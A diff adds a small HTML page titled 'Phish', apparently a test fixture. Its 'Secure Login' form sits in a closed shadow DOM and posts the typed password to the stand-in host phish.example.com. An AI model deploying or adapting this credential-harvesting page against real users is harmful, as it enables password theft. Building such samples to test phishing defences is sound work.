@@ -1,0 +1,11 @@
+<!DOCTYPE html><html><head><title>Phish</title></head><body><h1>Secure Login</h1><p><a href="page_1.html">Go to page_1.html</a></p>
+<p><a href="page_2.html">Go to page_2.html</a></p>
+<p><a href="page_3.html">Go to page_3.html</a></p>
+<p><a href="page_4.html">Go to page_4.html</a></p><div id="host"></div><script>
+        const host = document.getElementById('host');
+        const root = host.attachShadow({mode: 'closed'});
+        root.innerHTML = '<input type="password" id="p" placeholder="Enter Password"><button id="b">Login</button>';
+        root.getElementById('b').onclick = () => {
+            fetch('https://phish.example.com/p', {method: 'POST', body: root.getElementById('p').value}).catch(()=>{});
+        };
+    </script></body></html>
